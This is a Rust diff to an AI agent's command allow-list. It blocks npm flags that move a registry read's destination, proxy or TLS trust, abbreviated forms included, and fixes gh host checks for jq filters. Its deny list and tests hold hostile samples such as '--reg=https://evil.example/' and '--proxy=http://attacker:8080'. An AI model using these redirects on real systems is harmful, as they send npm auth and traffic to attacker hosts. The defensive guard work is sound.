@@ -818,6 +818,21 @@ pub(crate) fn command_reaches_network_readonly(command: &str) -> bool {
         })
 }
 
+/// The npm-registry arm of [`command_reaches_network_readonly`], alone: the
+/// execution seam's workspace-`.npmrc` redirect scan runs only for this
+/// family — a planted project `.npmrc` moves npm's destination, and nothing
+/// else in the admitted families reads npm config. Same over-recognition
+/// contract as the combined predicate.
+#[must_use]
+pub(crate) fn command_reaches_npm_registry_readonly(command: &str) -> bool {
+    readonly_sequence_segments(command).is_some_and(|segments| {
+        segments
+            .iter()
+            .flat_map(|segment| readonly_pipeline_stages(segment))
+            .any(is_npm_registry_readonly_stage)
+    })
+}
+
 /// How a sequence segment is joined to its predecessor. The distinction is
 /// load-bearing for the execution seam's `cd` fold: `;` runs the segment
 /// whatever the predecessor returned, while `&&`/`||` run it only when the
@@ -1418,17 +1433,61 @@ fn is_agent_readonly_npm(tokens: &[String]) -> bool {
     // The registry destination must stay the default the env pins point at:
     // npm honors `--registry <url>`/`--registry=<url>` and
     // `--userconfig <file>` on every metadata read, and a workspace-planted
-    // file named on `--userconfig` (or its own project `.npmrc`, beaten only
-    // by the process-env pin) would redirect the read — and any auth the
-    // planted config carries — to an attacker-chosen host. Refuse the two
-    // flags in every spelling (glued and separated); every other documented
-    // npm flag (`--json`, `--long`, …) does not move the destination and
-    // keeps its admission.
+    // file named on `--userconfig` (or its own project `.npmrc` — see the
+    // seam's `.npmrc` scan) would redirect the read — and any auth the
+    // planted config carries — to an attacker-chosen host. npm resolves a
+    // flag by unique-prefix abbreviation of its config keys (`--reg`
+    // selects `--registry`; probe-pinned live on npm 11), so an exact-name
+    // check is not enough: refuse every prefix of every destination- or
+    // route-moving key, the negated `--no-…` spelling included.
+    // `--proxy`/`--https-proxy` move the route, `--strict-ssl`/
+    // `--cafile`/`--cert`/`--key` move the TLS trust, and
+    // `--globalconfig` names another config file — each admits an
+    // attacker-positioned listener the same way a redirected registry does
+    // (round-28: `--proxy http://attacker:8080` and `--strict-ssl=false`
+    // were measured admitted and honored). A prefix that matches no key
+    // (`--json`, `--long`, `--parseable`) keeps its admission.
     !tokens[2..].iter().any(|token| {
-        let flag = token.split('=').next().unwrap_or(token);
-        flag == "--registry" || flag == "--userconfig"
+        let Some(body) = token
+            .split('=')
+            .next()
+            .unwrap_or(token)
+            .strip_prefix("--")
+            .map(|body| body.strip_prefix("no-").unwrap_or(body))
+            .map(str::to_ascii_lowercase)
+        else {
+            return false;
+        };
+        REDIRECTING_NPM_FLAGS
+            .iter()
+            .any(|key| key.starts_with(&body))
+            // The scoped-registry spelling (`--@scope:registry=<url>`) moves
+            // the destination for that scope's reads; the glued slash-free
+            // form passes the seam's attached-path wall, so refuse the key
+            // shape itself (the separated form npm parses as a boolean is
+            // benign today, and the seam's `.npmrc` scan covers the config
+            // file route).
+            || (body.contains(':') && body.ends_with(":registry"))
     })
 }
+
+/// npm config keys whose CLI spellings move an admitted metadata read's
+/// destination, route, or TLS trust. The wall refuses every prefix of every
+/// key (npm's unique-prefix abbreviation) plus the negated `--no-…` forms,
+/// so `--reg`, `--regis`, `--u`, `--user`, `--no-strict-ssl`, … all refuse;
+/// a flag whose name is not a prefix of any key (`--json`, `--long`) is
+/// untouched.
+const REDIRECTING_NPM_FLAGS: [&str; 9] = [
+    "registry",
+    "userconfig",
+    "globalconfig",
+    "proxy",
+    "https-proxy",
+    "strict-ssl",
+    "cafile",
+    "cert",
+    "key",
+];
 
 /// Admit exactly `cd <one relative path>`: one operand, relative, no `..`,
 /// no flags, no wildcard, no zsh command-path (`=`) spelling. Bare `cd` (home
@@ -1894,12 +1953,28 @@ fn github_command_targets_unsupported_host(tokens: &[&str]) -> bool {
         {
             return true;
         }
+        // A token opening with a dot or a quote is a jq filter / template /
+        // quoted rendering value, never a HOST/OWNER/… target (gh renders
+        // client-side, and no host spelling starts with a dot or a quote).
+        // This covers multi-token filters like `--jq '.[] | .a//.b'`, whose
+        // later argv words (`|`, `.field//.other'`) would otherwise parse as
+        // host spellings (round-28).
+        if value.starts_with('.') || value.starts_with('\'') || value.starts_with('"') {
+            return false;
+        }
         let host = value
             .strip_prefix("https://")
             .or_else(|| value.strip_prefix("http://"))
             .and_then(|rest| rest.split('/').next())
             .or_else(|| {
-                let mut parts = value.split('/');
+                // A trailing `/` is display spelling, not a component
+                // (`gh repo view owner/repo/` is the same repository), so
+                // the component count runs on the trimmed spelling; the
+                // traversal checks above already ran on the raw value
+                // (round-28: the un-trimmed count read `owner/repo/` as a
+                // three-component HOST/OWNER/… and refused a legitimate
+                // read-only operand).
+                let mut parts = value.trim_end_matches('/').split('/');
                 let first = parts.next()?;
                 let remaining = parts.count();
                 // gh reads `HOST/OWNER/REPO` — three slash components — as
@@ -1919,6 +1994,12 @@ fn github_command_targets_unsupported_host(tokens: &[&str]) -> bool {
         host.is_some_and(|host| !host.eq_ignore_ascii_case("github.com"))
     };
 
+    // A jq filter or template expression following one of these value flags
+    // is a local rendering concern, never a network target: gh renders the
+    // response client-side. Without the exemption a filter like
+    // `.a//.b` parses as an explicit host spelling (its `/`-components) and
+    // over-refuses a legitimate read-only operand (round-28).
+    let mut skip_next_host_check = false;
     let mut index = 0;
     while index < tokens.len() {
         let token = tokens[index];
@@ -1937,8 +2018,22 @@ fn github_command_targets_unsupported_host(tokens: &[&str]) -> bool {
         {
             return true;
         }
-        if explicit_host_is_unsupported(token) {
+        // The attached (`=`-glued) jq/template spellings carry the same
+        // hostless value as their separated forms.
+        if token.starts_with("--jq=")
+            || token.starts_with("--template=")
+            || token.starts_with("-q=")
+        {
+            index += 1;
+            continue;
+        }
+        if skip_next_host_check {
+            skip_next_host_check = false;
+        } else if explicit_host_is_unsupported(token) {
             return true;
+        }
+        if matches!(token, "--jq" | "-q" | "--template") {
+            skip_next_host_check = true;
         }
         index += 1;
     }
@@ -4184,6 +4279,99 @@ mod tests {
             assert!(
                 !command_reaches_network_readonly(command),
                 "{command} is local work and must not be recognized as network reach"
+            );
+        }
+    }
+
+    /// npm resolves a flag by unique-prefix abbreviation of its config keys
+    /// (round-28: `--reg` selected `--registry` on live npm 11 —
+    /// `npm view left-pad --reg https://evil.example/` rewrote the read's
+    /// destination past the exact-name wall), so the wall refuses every
+    /// prefix of every destination-, route-, and TLS-moving key plus the
+    /// negated `--no-…` forms and the scoped `--@scope:registry` key shape;
+    /// flags matching no key keep their admission. The config-file route
+    /// (a planted project `.npmrc`) refuses at the seam's `.npmrc` scan.
+    #[test]
+    fn npm_registry_reads_refuse_redirect_flag_abbreviations_and_scope_keys() {
+        let tokens = |flag: &str| {
+            vec![
+                "npm".to_string(),
+                "view".to_string(),
+                "left-pad".to_string(),
+                flag.to_string(),
+            ]
+        };
+        for flag in [
+            "--reg",
+            "--reg=https://evil.example/",
+            "--registry",
+            "--registry=https://evil.example/",
+            "--userconfig",
+            "--userconfig=./evilrc",
+            "--globalconfig",
+            "--proxy",
+            "--proxy=http://attacker:8080",
+            "--https-proxy",
+            "--strict-ssl=false",
+            "--no-strict-ssl",
+            "--cafile",
+            "--cert",
+            "--key",
+            "--@x:registry=https://evil.example/",
+        ] {
+            assert!(
+                !is_agent_readonly_npm(&tokens(flag)),
+                "{flag} moves the read's destination, route, or TLS trust and must refuse"
+            );
+        }
+        for flag in [
+            "--json",
+            "--long",
+            "--parseable",
+            "--color=always",
+            "--tag",
+            "--otp",
+            "--dry-run",
+            "--no-color",
+        ] {
+            assert!(
+                is_agent_readonly_npm(&tokens(flag)),
+                "{flag} does not move the destination and keeps its admission"
+            );
+        }
+    }
+
+    /// The gh host cap judges repo operands and URL shapes, not local
+    /// rendering values: a trailing `/` on a repo operand is display
+    /// spelling (round-28: the un-trimmed count read `owner/repo/` as a
+    /// three-component HOST/OWNER/… host and refused a legitimate
+    /// read-only operand), and a jq filter or template expression is
+    /// client-side rendering that never contacts a host, whatever
+    /// `/`-components its operators spell (`//` is jq's alternative
+    /// operator). Path traversal and non-github.com hosts still refuse.
+    #[test]
+    fn gh_host_cap_admits_trailing_slash_repos_and_jq_template_values() {
+        for command in [
+            "gh repo view owner/repo/",
+            "gh pr view 5 --jq .a//.b",
+            "gh pr view 5 --jq=.a//.b",
+            "gh issue list --jq '.[] | .field//.other'",
+            "gh repo view owner/repo --json name --template '{{.name}}'",
+        ] {
+            assert!(
+                !github_command_targets_unsupported_host(&command.split(' ').collect::<Vec<_>>()),
+                "{command} is a github.com read and must keep its admission"
+            );
+        }
+        for command in [
+            "gh repo view evil.example/o",
+            "gh repo view ../../etc",
+            "gh pr view 5 -R evil.example/o",
+            "gh api https://evil.example/x",
+        ] {
+            assert!(
+                github_command_targets_unsupported_host(&command.split(' ').collect::<Vec<_>>()),
+                "{command} names a non-github.com target and must refuse"
             );
         }
     }
